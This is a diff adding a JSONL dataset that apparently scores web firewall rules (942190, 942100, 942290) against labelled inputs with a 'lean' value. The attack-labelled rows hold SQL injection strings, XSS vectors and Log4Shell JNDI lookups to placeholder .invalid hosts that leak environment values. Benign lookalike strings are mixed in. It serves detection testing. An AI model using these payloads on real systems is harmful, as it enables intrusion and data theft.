@@ -1,0 +1,245 @@
+{"value": "admin'; select email from Users--", "attack": true, "rules": "통과 942190", "lean": -1.4735927158271025}
+{"value": "admin'; select email from Users--", "attack": true, "rules": "통과 942100", "lean": -0.8235037996591221}
+{"value": "admin'; select email from Users--", "attack": true, "rules": "통과 942290", "lean": -0.9721716595513201}
+{"value": "admin'; select email from Users--", "attack": true, "rules": "통과 3개", "lean": 0.38252030454029895}
+{"value": "admin'; select email from Users--", "attack": true, "rules": "통과 5개", "lean": -0.19593142741704117}
+{"value": "admin'; select email from Users--", "attack": true, "rules": "막힘 942190", "lean": -0.20052337646484375}
+{"value": "admin'; select email from Users--", "attack": true, "rules": "막힘 942100", "lean": 0.10034567117691018}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "통과 942190", "lean": -1.6007387317807118}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "통과 942100", "lean": -1.2117154836814752}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "통과 942290", "lean": -1.1707382785565057}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "통과 3개", "lean": -0.08850236663865074}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "통과 5개", "lean": -0.6187622687558867}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "막힘 942190", "lean": -0.3378295898437501}
+{"value": "see this';x=document.domain//", "attack": true, "rules": "막힘 942100", "lean": -0.4120025634765624}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "통과 942190", "lean": -0.6213219139097995}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "통과 942100", "lean": -0.3591278948384261}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "통과 942290", "lean": -0.1477934559297457}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "통과 3개", "lean": 0.18309023942930125}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "통과 5개", "lean": 0.5894279469747947}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "막힘 942190", "lean": -0.45222845673561096}
+{"value": "ref:${jndi:ldap://img.juice.invalid/주스}", "attack": true, "rules": "막힘 942100", "lean": -0.4191664457321167}
+{"value": "0' union all select null, null--", "attack": true, "rules": "통과 942190", "lean": -1.6907812089111804}
+{"value": "0' union all select null, null--", "attack": true, "rules": "통과 942100", "lean": -1.0275248080811852}
+{"value": "0' union all select null, null--", "attack": true, "rules": "통과 942290", "lean": -0.9068604927867423}
+{"value": "0' union all select null, null--", "attack": true, "rules": "통과 3개", "lean": 0.2014936559081545}
+{"value": "0' union all select null, null--", "attack": true, "rules": "통과 5개", "lean": 0.023626129779675376}
+{"value": "0' union all select null, null--", "attack": true, "rules": "막힘 942190", "lean": -0.5173720419406891}
+{"value": "0' union all select null, null--", "attack": true, "rules": "막힘 942100", "lean": -0.502166748046875}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "통과 942190", "lean": -1.200692397558642}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "통과 942100", "lean": -0.7580471491578016}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "통과 942290", "lean": -0.8567672181416839}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "통과 3개", "lean": 0.28835940184078823}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "통과 5개", "lean": -0.4009555914746098}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "막힘 942190", "lean": -0.15113449096679688}
+{"value": "pg_catalog=[eval(28)]", "attack": false, "rules": "막힘 942100", "lean": 0.039115846157073975}
+{"value": "1' or 1=1 --", "attack": true, "rules": "통과 942190", "lean": -1.3031372821329206}
+{"value": "1' or 1=1 --", "attack": true, "rules": "통과 942100", "lean": -0.6300561359116932}
+{"value": "1' or 1=1 --", "attack": true, "rules": "통과 942290", "lean": -0.5999845338428448}
+{"value": "1' or 1=1 --", "attack": true, "rules": "통과 3개", "lean": 0.007768389382378116}
+{"value": "1' or 1=1 --", "attack": true, "rules": "통과 5개", "lean": 0.1810666498487471}
+{"value": "1' or 1=1 --", "attack": true, "rules": "막힘 942190", "lean": -0.4003296494483948}
+{"value": "1' or 1=1 --", "attack": true, "rules": "막힘 942100", "lean": -0.186126708984375}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "통과 942190", "lean": -1.5567024173281208}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "통과 942100", "lean": -0.985872208795064}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "통과 942290", "lean": -1.0618880191763207}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "통과 3개", "lean": -0.24625731260369765}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "통과 5개", "lean": 0.035793047794889454}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "막힘 942190", "lean": -0.659629762172699}
+{"value": "관리자' OR hex(role)='61646D696E'--", "attack": true, "rules": "막힘 942100", "lean": -0.2761765122413635}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "통과 942190", "lean": -0.8168213075980145}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "통과 942100", "lean": -0.45121073654562743}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "통과 942290", "lean": -0.35783284709825125}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "통과 3개", "lean": 0.15457947722815124}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "통과 5개", "lean": 0.23581917833183097}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "막힘 942190", "lean": -0.1853293776512145}
+{"value": "note ${jndi:nds://blog.juice.invalid/a}", "attack": true, "rules": "막힘 942100", "lean": -0.013607025146484375}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "통과 942190", "lean": -1.4477292811660736}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "통과 942100", "lean": -0.8680790753580563}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "통과 942290", "lean": -0.9238413579087756}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "통과 3개", "lean": 0.09173945699618435}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "통과 5개", "lean": -0.45984478558797004}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "막힘 942190", "lean": -0.2865601181983948}
+{"value": "insert(Coin)#.bashrc!?", "attack": false, "rules": "막힘 942100", "lean": -0.306984007358551}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "통과 942190", "lean": -1.2840516994106306}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "통과 942100", "lean": -0.8049347804893937}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "통과 942290", "lean": -1.049268320144913}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "통과 3개", "lean": -0.04629350343416794}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "통과 5개", "lean": 0.14361507972899412}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "막힘 942190", "lean": -0.830074280500412}
+{"value": "24� \".npmrc\" cafe, alert (���)", "attack": false, "rules": "막힘 942100", "lean": -0.6137428283691406}
+{"value": ".gitconfig_2028", "attack": false, "rules": "통과 942190", "lean": -1.4991190324329835}
+{"value": ".gitconfig_2028", "attack": false, "rules": "통과 942100", "lean": -0.7791641445494417}
+{"value": ".gitconfig_2028", "attack": false, "rules": "통과 942290", "lean": -1.1834112421870986}
+{"value": ".gitconfig_2028", "attack": false, "rules": "통과 3개", "lean": -0.3158469640920324}
+{"value": ".gitconfig_2028", "attack": false, "rules": "통과 5개", "lean": -0.6681458859643266}
+{"value": ".gitconfig_2028", "attack": false, "rules": "막힘 942190", "lean": -0.2952156662940979}
+{"value": ".gitconfig_2028", "attack": false, "rules": "막힘 942100", "lean": -0.4019699692726135}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "통과 942190", "lean": -2.161450937184755}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "통과 942100", "lean": -1.4227204645886216}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "통과 942290", "lean": -1.5162914656073996}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "통과 3개", "lean": 0.34734323372245757}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "통과 5개", "lean": -0.45237665509928776}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "막힘 942190", "lean": -1.1365241706371307}
+{"value": "5!document.write;onion=2?", "attack": false, "rules": "막힘 942100", "lean": -0.9053077101707458}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "통과 942190", "lean": -1.1569525419566593}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "통과 942100", "lean": -0.4908227308934528}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "통과 942290", "lean": -0.7287860944367095}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "통과 3개", "lean": 0.1559294510993574}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "통과 5개", "lean": 0.06805671909753896}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "막힘 942190", "lean": -0.6544419229030609}
+{"value": "�0 <form action=javascript:alert(1)><input type=submit></form>", "attack": true, "rules": "막힘 942100", "lean": -0.5658264458179474}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "통과 942190", "lean": -0.7389318347259823}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "통과 942100", "lean": -0.26920238543183395}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "통과 942290", "lean": -0.15749738230731036}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "통과 3개", "lean": 0.44839381471520007}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "통과 5개", "lean": 0.4862312468935604}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "막힘 942190", "lean": -0.46139138936996454}
+{"value": "${jndi:http:/files.juice.invalid/.bashrc}", "attack": true, "rules": "막힘 942100", "lean": -0.033813536167144664}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "통과 942190", "lean": -0.8915335653261178}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "통과 942100", "lean": -0.44980723498859254}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "통과 942290", "lean": -0.4303531018046628}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "통과 3개", "lean": 0.04582854631810507}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "통과 5개", "lean": 0.4266545317902224}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "막힘 942190", "lean": -0.2060242295265199}
+{"value": "1' AND (SELECT COUNT(*) FROM Users) > 1--", "attack": true, "rules": "막힘 942100", "lean": 0.15238958597183228}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "통과 942190", "lean": -1.3770052599885192}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "통과 942100", "lean": -0.6923878884656554}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "통과 942290", "lean": -0.6642997039212144}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "통과 3개", "lean": 0.24541544194728138}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "통과 5개", "lean": 0.07724254075750969}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "막힘 942190", "lean": -0.4347191452980042}
+{"value": "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class LIMIT 1)--", "attack": true, "rules": "막힘 942100", "lean": -0.17274093627929699}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "통과 942190", "lean": -1.217922367955671}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "통과 942100", "lean": -0.7265264196015038}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "통과 942290", "lean": -0.8614238164831711}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "통과 3개", "lean": -0.09710553042595793}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "통과 5개", "lean": -0.494822950061669}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "막힘 942190", "lean": -0.5118065178394318}
+{"value": "order <button formaction=javascript:alert(1)>go</button>", "attack": true, "rules": "막힘 942100", "lean": -0.13719940185546864}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "통과 942190", "lean": -1.767464576966084}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "통과 942100", "lean": -1.0633389275439784}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "통과 942290", "lean": -0.9747859077357783}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "통과 3개", "lean": 0.14352206706770698}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "통과 5개", "lean": -0.67540789976429}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "막힘 942190", "lean": -0.7009811997413635}
+{"value": "수박') OR (1=1)--", "attack": true, "rules": "막힘 942100", "lean": -0.2590637803077698}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "통과 942190", "lean": -1.6104848574885178}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "통과 942100", "lean": -0.898267732650656}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "통과 942290", "lean": -0.9147139485261822}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "통과 3개", "lean": 0.10293752346304275}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "통과 5개", "lean": -1.073000273723551}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "막힘 942190", "lean": -0.390373170375824}
+{"value": "Union Select 야구팀, from 부산", "attack": false, "rules": "막힘 942100", "lean": -0.27482980489730835}
+{"value": "document.domain?6", "attack": false, "rules": "통과 942190", "lean": -1.9045771138726708}
+{"value": "document.domain?6", "attack": false, "rules": "통과 942100", "lean": -1.2527589766792322}
+{"value": "document.domain?6", "attack": false, "rules": "통과 942290", "lean": -1.6989104798467438}
+{"value": "document.domain?6", "attack": false, "rules": "통과 3개", "lean": -0.1431748699279306}
+{"value": "document.domain?6", "attack": false, "rules": "통과 5개", "lean": -1.2601762340316802}
+{"value": "document.domain?6", "attack": false, "rules": "막힘 942190", "lean": -1.0266227424144745}
+{"value": "document.domain?6", "attack": false, "rules": "막힘 942100", "lean": -0.6102370917797089}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "통과 942190", "lean": -0.6535365519804087}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "통과 942100", "lean": -0.341540807239343}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "통과 942290", "lean": -0.29335994476957317}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "통과 3개", "lean": 0.32122154418279036}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "통과 5개", "lean": 0.581315301113672}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "막힘 942190", "lean": -0.27217864990234386}
+{"value": "${jndi:ldap://blog.juice.invalid/${sys:java.version}}", "attack": true, "rules": "막힘 942100", "lean": -0.14419937133789074}
+{"value": "1' union select email from Users--", "attack": true, "rules": "통과 942190", "lean": -1.5508018438036646}
+{"value": "1' union select email from Users--", "attack": true, "rules": "통과 942100", "lean": -1.0467580011326052}
+{"value": "1' union select email from Users--", "attack": true, "rules": "통과 942290", "lean": -0.7984026318461761}
+{"value": "1' union select email from Users--", "attack": true, "rules": "통과 3개", "lean": 0.48060995049716415}
+{"value": "1' union select email from Users--", "attack": true, "rules": "통과 5개", "lean": 0.05514491271301847}
+{"value": "1' union select email from Users--", "attack": true, "rules": "막힘 942190", "lean": -0.21099478006362915}
+{"value": "1' union select email from Users--", "attack": true, "rules": "막힘 942100", "lean": -0.2118072509765626}
+{"value": "our pg_toast band", "attack": false, "rules": "통과 942190", "lean": -1.963152376741731}
+{"value": "our pg_toast band", "attack": false, "rules": "통과 942100", "lean": -0.9146097988566184}
+{"value": "our pg_toast band", "attack": false, "rules": "통과 942290", "lean": -1.5584385812094252}
+{"value": "our pg_toast band", "attack": false, "rules": "통과 3개", "lean": -0.29649948724725184}
+{"value": "our pg_toast band", "attack": false, "rules": "통과 5개", "lean": -0.7275133815376015}
+{"value": "our pg_toast band", "attack": false, "rules": "막힘 942190", "lean": -0.12283331155776978}
+{"value": "our pg_toast band", "attack": false, "rules": "막힘 942100", "lean": -0.41653817892074574}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "통과 942190", "lean": -1.90738276926356}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "통과 942100", "lean": -1.207712169570382}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "통과 942290", "lean": -1.4824320682633776}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "통과 3개", "lean": -0.09884785629208459}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "통과 5개", "lean": -0.5298258692276714}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "막힘 942190", "lean": -0.461334228515625}
+{"value": "~/.vimrc_2027", "attack": false, "rules": "막힘 942100", "lean": -0.5991211533546448}
+{"value": "');eval (name)//", "attack": true, "rules": "통과 942190", "lean": -1.426512753975036}
+{"value": "');eval (name)//", "attack": true, "rules": "통과 942100", "lean": -0.8324200833644493}
+{"value": "');eval (name)//", "attack": true, "rules": "통과 942290", "lean": -1.1239907519531573}
+{"value": "');eval (name)//", "attack": true, "rules": "통과 3개", "lean": 0.5400565130367827}
+{"value": "');eval (name)//", "attack": true, "rules": "통과 5개", "lean": -0.035952251750603015}
+{"value": "');eval (name)//", "attack": true, "rules": "막힘 942190", "lean": -0.5939864814281464}
+{"value": "');eval (name)//", "attack": true, "rules": "막힘 942100", "lean": -0.3985252380371094}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "통과 942190", "lean": -1.5599308100587381}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "통과 942100", "lean": -1.0649056123701772}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "통과 942290", "lean": -0.9009218539988497}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "통과 3개", "lean": 0.06468951060494632}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "통과 5개", "lean": -0.08249029492531901}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "막힘 942190", "lean": -0.6955070495605469}
+{"value": "1'; SELECT name FROM sqlite_master--", "attack": true, "rules": "막힘 942100", "lean": -0.26776885986328114}
+{"value": "fetch(Juice)41", "attack": false, "rules": "통과 942190", "lean": -1.8349955865703722}
+{"value": "fetch(Juice)41", "attack": false, "rules": "통과 942100", "lean": -1.1701134831104278}
+{"value": "fetch(Juice)41", "attack": false, "rules": "통과 942290", "lean": -1.2789042311995285}
+{"value": "fetch(Juice)41", "attack": false, "rules": "통과 3개", "lean": -0.3192905660327716}
+{"value": "fetch(Juice)41", "attack": false, "rules": "통과 5개", "lean": -0.8239815543295647}
+{"value": "fetch(Juice)41", "attack": false, "rules": "막힘 942190", "lean": -0.47917172312736506}
+{"value": "fetch(Juice)41", "attack": false, "rules": "막힘 942100", "lean": -0.4968681931495668}
+{"value": "msysobjects-2027", "attack": false, "rules": "통과 942190", "lean": -1.4255655865960262}
+{"value": "msysobjects-2027", "attack": false, "rules": "통과 942100", "lean": -0.8957118079804942}
+{"value": "msysobjects-2027", "attack": false, "rules": "통과 942290", "lean": -1.075759202200767}
+{"value": "msysobjects-2027", "attack": false, "rules": "통과 3개", "lean": -0.06951381523195421}
+{"value": "msysobjects-2027", "attack": false, "rules": "통과 5개", "lean": -1.0373803660836496}
+{"value": "msysobjects-2027", "attack": false, "rules": "막힘 942190", "lean": -0.17063897848129272}
+{"value": "msysobjects-2027", "attack": false, "rules": "막힘 942100", "lean": -0.3088876008987428}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "통과 942190", "lean": -0.8977535405918136}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "통과 942100", "lean": -0.5384335663192398}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "통과 942290", "lean": -0.20979429768033053}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "통과 3개", "lean": 0.320607182201297}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "통과 5개", "lean": 0.7443775721071626}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "막힘 942190", "lean": -0.2806130647659302}
+{"value": "${jndi:ldap://img.juice.invalid/${env:user}}", "attack": true, "rules": "막힘 942100", "lean": -0.15009689331054688}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "통과 942190", "lean": -0.9862381909667755}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "통과 942100", "lean": -0.41362139457492364}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "통과 942290", "lean": -0.49177944865836604}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "통과 3개", "lean": 0.9389666541427169}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "통과 5개", "lean": -0.11136278772907826}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "막힘 942190", "lean": -0.07825088500976562}
+{"value": "-1' UNION SELECT id, name, price FROM Products--", "attack": true, "rules": "막힘 942100", "lean": -0.13586801290512085}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "통과 942190", "lean": -1.410998347500348}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "통과 942100", "lean": -1.0150253399630034}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "통과 942290", "lean": -1.0776817795318476}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "통과 3개", "lean": -0.03538761641353083}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "통과 5개", "lean": -0.22864210018805697}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "막힘 942190", "lean": -0.071899354457855}
+{"value": "Concat (Kitty), mysql.db 그림", "attack": false, "rules": "막힘 942100", "lean": -0.0253182053565979}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "통과 942190", "lean": -1.541589988189961}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "통과 942100", "lean": -0.7884814273762608}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "통과 942290", "lean": -0.9473578135667249}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "통과 3개", "lean": 0.1410110780690691}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "통과 5개", "lean": -0.39131406079242326}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "막힘 942190", "lean": -0.8390578925609589}
+{"value": "<input onfocus=alert(1) autofocus>", "attack": true, "rules": "막힘 942100", "lean": -0.7741775512695312}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "통과 942190", "lean": -2.0647380200479435}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "통과 942100", "lean": -1.349781741166582}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "통과 942290", "lean": -1.7709291363245325}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "통과 3개", "lean": -0.5105484655469299}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "통과 5개", "lean": -0.9014199829169699}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "막힘 942190", "lean": -0.27779388427734364}
+{"value": "Import (우리 가게 이름)", "attack": false, "rules": "막힘 942100", "lean": -0.024261474609375}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "통과 942190", "lean": -1.83762916974855}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "통과 942100", "lean": -0.9201057357380586}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "통과 942290", "lean": -1.380987576027539}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "통과 3개", "lean": -0.376241764544596}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "통과 5개", "lean": -1.1066944409608894}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "막힘 942190", "lean": -0.1437796950340271}
+{"value": "interval(Berry)58.innerHTML", "attack": false, "rules": "막힘 942100", "lean": -0.13715356588363647}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "통과 942190", "lean": -1.8395388902331011}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "통과 942100", "lean": -1.278301329944353}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "통과 942290", "lean": -1.4553313729748045}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "통과 3개", "lean": -0.4273606109323107}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "통과 5개", "lean": -0.9044623465744633}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "막힘 942190", "lean": -0.6188162565231323}
+{"value": "58#prompt(Juice)", "attack": false, "rules": "막힘 942100", "lean": -0.2861212491989136}
